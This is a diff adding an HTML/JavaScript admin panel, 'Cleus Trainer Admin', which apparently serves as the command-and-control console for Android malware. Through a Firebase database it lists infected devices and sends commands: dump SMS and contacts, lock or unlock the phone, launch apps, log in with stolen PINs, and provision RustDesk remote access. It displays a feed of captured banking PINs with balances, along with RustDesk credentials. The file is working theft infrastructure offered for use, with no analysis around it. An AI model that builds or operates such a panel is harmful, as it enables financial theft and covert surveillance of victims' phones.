@@ -1,0 +1,220 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Cleus Trainer Admin</title>
+<style>
+  :root { --bg:#0b1220; --panel:#111a2e; --line:#1e2b45; --fg:#e6edf7; --muted:#7d8aa3; --accent:#38bdf8; --ok:#22c55e; --bad:#ef4444; }
+  * { box-sizing: border-box; }
+  body { margin:0; font:14px/1.5 ui-sans-serif,system-ui,Segoe UI,Roboto; background:var(--bg); color:var(--fg); }
+  .wrap { max-width:1200px; margin:0 auto; padding:20px; }
+  h1 { font-size:18px; margin:0 0 16px; letter-spacing:.4px; }
+  .grid { display:grid; grid-template-columns: 320px 1fr; gap:16px; }
+  .panel { background:var(--panel); border:1px solid var(--line); border-radius:10px; padding:14px; }
+  .hidden { display:none !important; }
+  input,button { font:inherit; }
+  input { width:100%; padding:9px 10px; border-radius:8px; border:1px solid var(--line); background:#0c1424; color:var(--fg); margin:4px 0 10px; }
+  button { padding:8px 12px; border-radius:8px; border:1px solid var(--line); background:#16233c; color:var(--fg); cursor:pointer; }
+  button.primary { background:var(--accent); color:#04101e; border-color:var(--accent); font-weight:600; }
+  button.danger { background:#3a1414; border-color:#7a1f1f; }
+  .dev { padding:8px 10px; border-radius:8px; cursor:pointer; border:1px solid transparent; }
+  .dev:hover, .dev.sel { background:#16233c; border-color:var(--line); }
+  .dot { display:inline-block; width:8px; height:8px; border-radius:50%; margin-right:8px; background:var(--bad); }
+  .dot.on { background:var(--ok); }
+  .muted { color:var(--muted); font-size:12px; }
+  pre { white-space:pre-wrap; word-break:break-word; background:#0a1120; border:1px solid var(--line); border-radius:8px; padding:10px; max-height:360px; overflow:auto; font-size:12px; }
+  .row { display:flex; gap:8px; flex-wrap:wrap; }
+  .tag { font-size:11px; padding:2px 6px; border-radius:6px; background:#1a2942; color:var(--muted); }
+  .pin { border-bottom:1px dashed var(--line); padding:8px 0; }
+  .pin b { color:var(--accent); font-size:16px; letter-spacing:2px; }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>CLEUS TRAINER // ADMIN</h1>
+
+  <section id="gateBox" class="panel hidden">
+    <input id="gate" type="password" placeholder="access key" autocomplete="current-password" />
+    <button class="primary" id="gateBtn">Unlock</button>
+    <span id="gateMsg" class="muted"></span>
+  </section>
+
+  <section id="app" class="hidden">
+    <div class="grid">
+      <div class="panel">
+        <div class="row" style="justify-content:space-between;align-items:center;margin-bottom:8px">
+          <strong>Devices</strong>
+          <button id="lockBtn" class="danger">Lock panel</button>
+        </div>
+        <div id="devices" class="muted">loading…</div>
+      </div>
+
+      <div class="panel">
+        <div id="empty" class="muted">Pick a device on the left.</div>
+        <div id="detail" class="hidden">
+          <div class="row" style="justify-content:space-between;align-items:center">
+            <div><strong id="devTitle"></strong><div class="muted" id="devInfo"></div></div>
+            <span class="tag" id="devState">offline</span>
+          </div>
+
+          <h3 style="margin:16px 0 6px;font-size:13px">Remote control</h3>
+          <div class="row">
+            <button data-cmd="LOCK">Lock</button>
+            <button data-cmd="UNLOCK">Unlock</button>
+            <button data-cmd="LOCKHOLD">Lock hold</button>
+            <button data-cmd="SELFTEST">Selftest</button>
+            <button data-cmd="SMS">Dump SMS</button>
+            <button data-cmd="CONTACTS">Dump contacts</button>
+            <button data-cmd="PROVISION">Provision RustDesk</button>
+          </div>
+          <div class="row" style="margin-top:8px">
+            <input id="cmdArg" placeholder="argument (pkg, pkg|pin, toast text)" style="flex:1;margin:0" />
+            <button data-cmd="LAUNCH">Launch</button>
+            <button data-cmd="LOGIN">Login</button>
+            <button data-cmd="TOAST">Toast</button>
+          </div>
+
+          <h3 style="margin:16px 0 6px;font-size:13px">PIN feed</h3>
+          <div id="pins" class="muted">none yet</div>
+
+          <h3 style="margin:16px 0 6px;font-size:13px">RustDesk</h3>
+          <pre id="rustdesk">—</pre>
+
+          <h3 style="margin:16px 0 6px;font-size:13px">Results</h3>
+          <pre id="results">—</pre>
+        </div>
+      </div>
+    </div>
+  </section>
+</div>
+
+<script type="module">
+import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+import { getAuth, signInAnonymously } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-auth.js";
+import { getDatabase, ref, onValue, push, set } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+const ACCESS_KEY = "password4321";
+
+const firebaseConfig = {
+  apiKey: "FILL_ME",
+  authDomain: "FILL_ME.firebaseapp.com",
+  databaseURL: "https://FILL_ME-default-rtdb.firebaseio.com",
+  projectId: "FILL_ME",
+  appId: "FILL_ME"
+};
+
+const app = initializeApp(firebaseConfig);
+const auth = getAuth(app);
+const db = getDatabase(app);
+const $ = (id) => document.getElementById(id);
+let current = null;
+let listeners = [];
+let ready = false;
+
+async function ensureAuth() {
+  if (ready) return;
+  await signInAnonymously(auth);
+  ready = true;
+}
+
+function showGate() {
+  $("gateBox").classList.remove("hidden");
+  $("app").classList.add("hidden");
+  $("gate").value = "";
+  sessionStorage.removeItem("cleus_ok");
+}
+
+$("gateBtn").onclick = async () => {
+  const v = $("gate").value.trim();
+  if (v !== ACCESS_KEY) { $("gateMsg").textContent = "wrong key"; return; }
+  $("gateMsg").textContent = "signing in…";
+  try {
+    await ensureAuth();
+    sessionStorage.setItem("cleus_ok", "1");
+    $("gateBox").classList.add("hidden");
+    $("app").classList.remove("hidden");
+    $("gateMsg").textContent = "";
+    loadDevices();
+  } catch (e) { $("gateMsg").textContent = e.message; }
+};
+$("gate").addEventListener("keydown", (e) => { if (e.key === "Enter") $("gateBtn").click(); });
+
+$("lockBtn").onclick = () => {
+  listeners.forEach(f => f()); listeners = []; current = null;
+  showGate();
+};
+
+function loadDevices() {
+  onValue(ref(db, "devices"), (snap) => {
+    const box = $("devices");
+    box.innerHTML = "";
+    if (!snap.exists()) { box.textContent = "no devices yet"; return; }
+    for (const [id, d] of Object.entries(snap.val())) {
+      const online = d?.info?.online === true;
+      const el = document.createElement("div");
+      el.className = "dev" + (current === id ? " sel" : "");
+      el.innerHTML = `<span class="dot ${online ? "on" : ""}"></span>${d?.info?.model ?? "device"}
+        <div class="muted">${id}</div>`;
+      el.onclick = () => selectDevice(id);
+      box.appendChild(el);
+    }
+  });
+}
+
+function selectDevice(id) {
+  current = id;
+  document.querySelectorAll(".dev").forEach(e => e.classList.remove("sel"));
+  $("empty").classList.add("hidden");
+  $("detail").classList.remove("hidden");
+  $("devTitle").textContent = id;
+  listeners.forEach(f => f()); listeners = [];
+
+  listeners.push(onValue(ref(db, `devices/${id}/info`), (s) => {
+    const v = s.val() || {};
+    $("devInfo").textContent = `model ${v.model ?? "?"} · sdk ${v.sdk ?? "?"}`;
+    $("devState").textContent = v.online ? "online" : "offline";
+    $("devState").style.color = v.online ? "var(--ok)" : "var(--bad)";
+  }));
+  listeners.push(onValue(ref(db, `devices/${id}/events/pins`), (s) => {
+    const box = $("pins");
+    if (!s.exists()) { box.textContent = "none yet"; return; }
+    box.innerHTML = "";
+    Object.values(s.val()).reverse().slice(0, 30).forEach(p => {
+      const d = document.createElement("div");
+      d.className = "pin";
+      d.innerHTML = `<b>${p.pin}</b> · ${p.balance} <span class="tag">${p.package.split(".").pop()}</span>
+        <div class="muted">${new Date(p.ts).toLocaleString()}</div>`;
+      box.appendChild(d);
+    });
+  }));
+  listeners.push(onValue(ref(db, `devices/${id}/rustdesk`), (s) => {
+    const v = s.val();
+    $("rustdesk").textContent = v ? `ID: ${v.id}\nPWD: ${v.pwd}\n${new Date(v.ts).toLocaleString()}` : "—";
+  }));
+  listeners.push(onValue(ref(db, `devices/${id}/results`), (s) => {
+    const v = s.val();
+    $("results").textContent = v ? JSON.stringify(Object.values(v).slice(-10), null, 2) : "—";
+  }));
+}
+
+document.querySelectorAll("[data-cmd]").forEach(btn => {
+  btn.onclick = async () => {
+    if (!current) return;
+    await set(push(ref(db, `devices/${current}/commands`)), {
+      cmd: btn.dataset.cmd, arg: $("cmdArg").value, ts: Date.now()
+    });
+    $("cmdArg").value = "";
+  };
+});
+
+(async () => {
+  if (sessionStorage.getItem("cleus_ok") === "1") {
+    try { await ensureAuth(); $("app").classList.remove("hidden"); loadDevices(); return; }
+    catch { showGate(); return; }
+  }
+  showGate();
+})();
+</script>
+</body>
+</html>
